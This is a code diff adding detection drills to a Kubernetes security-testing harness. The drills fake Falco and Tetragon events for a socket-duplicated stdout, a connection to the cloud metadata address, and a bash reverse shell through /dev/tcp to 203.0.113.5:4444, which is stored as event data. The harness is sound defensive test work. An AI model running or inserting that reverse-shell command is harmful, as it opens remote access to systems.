@@ -475,6 +475,53 @@ def _stage_shadow(inputs: Inputs, t: Target, ts: str) -> str:
     return why
 
 
+STDIO_RULE = "kube-noob drill: stream copy"
+METADATA_RULE = "kube-noob drill: link local"
+
+
+def _stage_fields(inputs: Inputs, t: Target, ts: str, rule: str, fields: dict[str, Any]) -> str:
+    """A Falco rule of the operator's own at Notice, whose output fields are the stock rule's (G570)."""
+    why = _needs_falco(inputs)
+    if not why and inputs.sensor is not None:
+        event = _falco(t, ts, priority="Notice")
+        event["rule"] = rule
+        event["output"] = f"Notice {rule}"
+        event["output_fields"] |= fields
+        inputs.sensor.append(json.dumps(event))
+    return why
+
+
+def _stage_stdio(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_fields(
+        inputs,
+        t,
+        ts,
+        STDIO_RULE,
+        {"evt.type": "dup", "fd.type": "ipv4", "evt.rawres": 1, "proc.tty": 0},
+    )
+
+
+def _stage_metadata(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_fields(inputs, t, ts, METADATA_RULE, {"evt.type": "connect", "fd.sip": "169.254.169.254"})
+
+
+def _stage_dev_tcp(inputs: Inputs, t: Target, ts: str) -> str:
+    """A shell in the pod's own container whose arguments redirect through ``/dev/tcp`` (G570)."""
+    why = _needs_tetragon(inputs)
+    containers = _get(t.pod, "spec", "containers") or []
+    name = str(containers[0].get("name") or "") if containers and isinstance(containers[0], dict) else ""
+    if not why and not name:
+        why = "the pod spec names no container to run the shell in"
+    if not why and inputs.sensor is not None:
+        body = _shadow_exec(t, ts)
+        process = body["process_exec"]["process"]
+        process["binary"] = "/bin/bash"
+        process["arguments"] = "-c 'bash -i >& /dev/tcp/203.0.113.5/4444 0>&1'"
+        process["pod"]["container"]["name"] = name
+        inputs.sensor.append(json.dumps(body))
+    return why
+
+
 def _workload(report: dict[str, Any], ref: str) -> dict[str, Any]:
     return next((w for w in report.get("workloads", []) if w.get("workload") == ref), {})
 
@@ -672,6 +719,33 @@ DRILLS: tuple[Drill, ...] = (
         "give Tetragon's process_exec events for the pod's node, with the pod and container names",
         _stage_shadow,
         _because(SHADOW),
+    ),
+    Drill(
+        "stdio-to-network",
+        "stdout duplicated onto a network socket in the pod, under a Falco rule name of the operator's own, at Notice",
+        "G570",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, evt.rawres, fd.type and container.id",
+        _stage_stdio,
+        _because("network socket"),
+    ),
+    Drill(
+        "metadata-connect",
+        "a connection from the pod to the cloud metadata address, under a Falco rule name of the operator's own",
+        "G570",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, fd.sip and container.id",
+        _stage_metadata,
+        _because(METADATA_RULE),
+    ),
+    Drill(
+        "dev-tcp",
+        "a shell in the pod's own container whose command line redirects through /dev/tcp",
+        "G570",
+        "sensor-events",
+        "give Tetragon's process_exec events for the pod, with the process arguments",
+        _stage_dev_tcp,
+        _because("/dev/tcp"),
     ),
 )
 
